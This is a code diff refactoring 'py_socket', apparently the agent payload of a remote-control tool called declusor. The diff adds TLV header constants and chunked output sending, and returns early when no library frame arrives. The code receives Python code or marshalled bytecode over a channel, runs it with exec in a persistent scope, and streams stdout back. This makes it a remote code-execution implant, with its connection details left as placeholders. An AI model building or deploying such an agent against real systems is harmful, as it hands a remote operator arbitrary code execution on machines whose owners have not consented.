@@ -10,23 +10,25 @@ import sys
 from types import CodeType
 from typing import Any, Dict, Optional, Tuple
 
-HOST, PORT, ACK = ("$DECLUSOR_HOST", int("$DECLUSOR_PORT"), bytes.fromhex("$DECLUSOR_ACK"))
+ACK = bytes.fromhex("$DECLUSOR_ACK")
 CH_EXIT = int("$DECLUSOR_CH_EXIT")
 CH_STDOUT = int("$DECLUSOR_CH_STDOUT")
 CH_HEARTBEAT = int("$DECLUSOR_CH_HEARTBEAT")
 MAX_TLV_FRAME_SIZE = int("$DECLUSOR_MAX_TLV_FRAME_SIZE")
+TLV_HEADER_FORMAT = ">BI"
+TLV_HEADER_SIZE = 5
 SESSION_SCOPE: Dict[str, Any] = {"__name__": "__declusor__"}
 
 "$DECLUSOR_TRANSPORT_CONNECTOR"
 
 
 def _read_frame(chan: Any) -> Optional[Tuple[int, bytes]]:
-    header = chan.read_exact(5)
+    header = chan.read_exact(TLV_HEADER_SIZE)
 
     if header is None:
         return None
 
-    channel, length = struct.unpack(">BI", header)
+    channel, length = struct.unpack(TLV_HEADER_FORMAT, header)
 
     if length > MAX_TLV_FRAME_SIZE:
         raise ValueError(f"TLV frame payload exceeds maximum size of {MAX_TLV_FRAME_SIZE} bytes.")
@@ -43,7 +45,12 @@ def _send_frame(chan: Any, channel: int, data: bytes) -> None:
     if len(data) > MAX_TLV_FRAME_SIZE:
         raise ValueError(f"TLV frame payload exceeds maximum size of {MAX_TLV_FRAME_SIZE} bytes.")
 
-    chan.write(struct.pack(">BI", channel, len(data)) + data)
+    chan.write(struct.pack(TLV_HEADER_FORMAT, channel, len(data)) + data)
+
+
+def _send_chunked(chan: Any, channel: int, data: bytes) -> None:
+    for offset in range(0, len(data), MAX_TLV_FRAME_SIZE):
+        _send_frame(chan, channel, data[offset : offset + MAX_TLV_FRAME_SIZE])
 
 
 def _compile_or_unmarshal(payload_bytes: bytes, filename: str) -> CodeType:
@@ -75,7 +82,7 @@ def _execute(payload_bytes: bytes, chan: Any) -> None:
     output = buf.getvalue().encode(errors="replace")
 
     if output:
-        _send_frame(chan, CH_STDOUT, output)
+        _send_chunked(chan, CH_STDOUT, output)
 
     _send_frame(chan, CH_EXIT, b"")
 
@@ -108,15 +115,17 @@ def main() -> None:
 
         libraries_frame = _read_frame(chan)
 
-        if libraries_frame is not None:
-            _, libraries_bytes = libraries_frame
+        if libraries_frame is None:
+            return
 
-            try:
-                libraries_code = _compile_or_unmarshal(libraries_bytes, "<libraries>")
-                exec(libraries_code, SESSION_SCOPE)
-            except (Exception, SystemExit) as exc:
-                err_msg = f"[py_socket library error] {type(exc).__name__}: {exc}\n"
-                sys.stderr.write(err_msg)
+        _, libraries_bytes = libraries_frame
+
+        try:
+            libraries_code = _compile_or_unmarshal(libraries_bytes, "<libraries>")
+            exec(libraries_code, SESSION_SCOPE)
+        except (Exception, SystemExit) as exc:
+            err_msg = f"[py_socket library error] {type(exc).__name__}: {exc}\n"
+            sys.stderr.write(err_msg)
 
         chan.write(ACK)
 
